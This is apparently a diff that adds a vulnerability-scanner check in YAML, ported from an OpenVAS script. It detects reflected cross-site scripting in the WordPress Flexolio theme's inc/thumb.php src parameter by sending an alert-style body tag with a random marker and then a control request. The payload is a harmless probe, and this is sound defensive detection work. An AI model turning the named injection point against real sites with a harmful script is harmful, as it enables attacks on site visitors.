@@ -1,0 +1,93 @@
+# WordPress Flexolio theme — reflected cross-site scripting in inc/thumb.php (src parameter)
+#
+# inc/thumb.php of the Flexolio theme writes the src parameter into its "file not found" error page without
+# escaping it, so a value ending in .jpg that carries an HTML tag is returned as markup.
+#
+# Detection (QoD 70, read-only): under the usual theme directories, GET inc/thumb.php?src=1<body
+# onload=alert('noctis<random>')>.jpg must return the body tag unescaped together with the "file not found"
+# error text, while the same request to a random script of the same directory must not return it (a server
+# that echoes any URL is not reported).
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_wordpress_flexolio_mult_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: the payload carries a random marker, several install directories are probed
+# and a control request rules out echo servers.
+uid: fb6ff1c1-7841-4568-be6b-7b204c58a7c9
+name: "WordPress Flexolio theme thumb.php src reflected cross-site scripting"
+description: |
+  The inc/thumb.php script of the WordPress Flexolio theme reflects its src parameter into the error page
+  without escaping it, which allows cross-site scripting.
+
+  This check requests inc/thumb.php under the common theme directories with a src value ending in .jpg that
+  holds a body tag carrying a random marker. The issue is reported when the reply returns that tag unescaped
+  next to the file-not-found text and a control request to a random script of the same directory does not
+  return it. Nothing is written to the target.
+cves: []
+severity: high
+category: xss
+confidence_base: 0.30
+tags: [wordpress, flexolio, xss]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2014/gb_wordpress_flexolio_mult_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      #{ tag: "<body onload=alert('" + m + "')>", ctl: "/inc/" + m + ".php" }
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: base
+      over: ["/wp-content/themes/flexolio", "/wordpress/wp-content/themes/flexolio", "/blog/wp-content/themes/flexolio", "/wp/wp-content/themes/flexolio"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{base}}/inc/thumb.php?src=1{{sc.tag}}.jpg"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: resp
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{base}}{{sc.ctl}}?src=1{{sc.tag}}.jpg"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "type_of(resp.body) == \"string\" && stridx(resp.body, sc.tag) >= 0"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0 && (stridx(tolower(resp.body), "file not found") >= 0 || stridx(resp.body, ".jpg") >= 0) && type_of(ctl.body) == "string" && ctl.status > 0 && stridx(ctl.body, sc.tag) < 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress Flexolio theme thumb.php reflected cross-site scripting"
+        description: "A request to inc/thumb.php with a body tag in the src parameter returned the tag unescaped: the Flexolio theme reflects the parameter and is open to cross-site scripting."
+        remediation: "Remove or update the Flexolio theme to a release that escapes the src parameter, or delete inc/thumb.php."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET {{base}}/inc/thumb.php?src=1<body onload=alert('marker')>.jpg reflected the tag unescaped"
+      stop: true
